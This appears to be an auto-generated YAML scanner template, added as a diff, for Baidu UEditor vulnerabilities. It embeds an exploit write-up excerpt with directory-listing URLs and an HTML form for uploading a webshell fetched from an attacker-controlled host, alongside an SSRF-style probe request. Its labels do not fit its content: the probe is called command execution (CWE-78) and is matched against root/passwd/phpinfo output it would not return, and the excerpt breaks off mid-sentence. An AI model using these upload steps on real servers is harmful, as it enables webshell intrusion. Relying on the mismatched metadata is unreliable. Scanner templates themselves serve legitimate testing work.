@@ -1,0 +1,128 @@
+Id:
+VulnIde: 'vuln-Tss-6145'
+Name: 'Ueditor编辑器漏洞总结'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/Public/static/ueditor/php/getRemoteImage.php'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 6.1; WOW64; rv:55.0) Gecko/20100101Firefox/55.0
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      upfile=https://www.google.com/?%23.jpg
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Ueditor编辑器漏洞总结
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EUeditor编辑器漏洞总结%3C/h1%3E
+  %3Ch2%3E漏洞描述%3C/h2%3E
+  %3Cp%3EUEditor 是由百度「FEX前端研发团队」开发的所见即所得富文本web编辑器，具有轻量，可定制，注重用户体验等特点，开源基于MIT协议，允许自由使用和修改代码。%3C/p%3E
+  %3Cp%3E界面如下：%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240629/1719664918823603.webp" alt="image"%3E%3C/p%3E
+  %3Ch2%3E漏洞复现%3C/h2%3E
+  %3Ch3%3E0x01 文件读取漏洞%3C/h3%3E
+  %3Cp%3Efile 目录文件读取：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Ehttp://www.xxxx.com/net/controller.ashx?action=listfile
+  %3C/pre%3E
+  %3Cp%3Eimage 目录文件读取：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Ehttp://www.xxxx.com/ueditor/net/controller.ashx?action=listimage
+  %3C/pre%3E
+  %3Ch3%3E0x02 .net版本 任意文件上传%3C/h3%3E
+  %3Cp%3E只适用于 .net 版本，存在于1.4.3.3、1.5.0和1.3.6版本中。%3C/p%3E
+  %3Cp%3E准备一台服务区存放图片马或者需要上传的文件，本地构造一个 html 页面用于上传使用%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E<form action="http://www.xxxx.com/ueditor/net/controller.ashx?action=catchimage" enctype="application/x-www-form-urlencoded" method="POST">
+   <p>shell addr: <input type="text" name="source[]" /></p>
+   <input type="submit" value="Submit" />
+  </form>
+  %3C/pre%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240629/1719664918839611.webp" alt="image"%3E%3C/p%3E
+  %3Cul%3E
+  %3Cli%3Eshell addr 处填写服务器上图片码地址，构造成
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-11758）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=111758
+  http://xxxx/1.gif?.aspx
+  https://www.baidu.com/img/baidu_jgylogo3.gif
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Ueditor编辑器漏洞总结
+    Description: |
+      【语料描述】Ueditor编辑器漏洞总结
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EUeditor编辑器漏洞总结%3C/h1%3E
+      %3Ch2%3E漏洞描述%3C/h2%3E
+      %3Cp%3EUEditor 是由百度「FEX前端研发团队」开发的所见即所得富文本web编辑器，具有轻量，可定制，注重用户体验等特点，开源基于MIT协议，允许自由使用和修改代码。%3C/p%3E
+      %3Cp%3E界面如下：%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240629/1719664918823603.webp" alt="image"%3E%3C/p%3E
+      %3Ch2%3E漏洞复现%3C/h2%3E
+      %3Ch3%3E0x01 文件读取漏洞%3C/h3%3E
+      %3Cp%3Efile 目录文件读取：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Ehttp://www.xxxx.com/net/controller.ashx?action=listfile
+      %3C/pre%3E
+      %3Cp%3Eimage 目录文件读取：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Ehttp://www.xxxx.com/ueditor/net/controller.ashx?action=listimage
+      %3C/pre%3E
+      %3Ch3%3E0x02 .net版本 任意文件上传%3C/h3%3E
+      %3Cp%3E只适用于 .net 版本，存在于1.4.3.3、1.5.0和1.3.6版本中。%3C/p%3E
+      %3Cp%3E准备一台服务区存放图片马或者需要上传的文件，本地构造一个 html 页面用于上传使用%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E<form action="http://www.xxxx.com/ueditor/net/controller.ashx?action=catchimage" enctype="application/x-www-form-urlencoded" method="POST">
+       <p>shell addr: <input type="text" name="source[]" /></p>
+       <input type="submit" value="Submit" />
+      </form>
+      %3C/pre%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240629/1719664918839611.webp" alt="image"%3E%3C/p%3E
+      %3Cul%3E
+      %3Cli%3Eshell addr 处填写服务器上图片码地址，构造成
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-11758）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-11758)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-11758). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
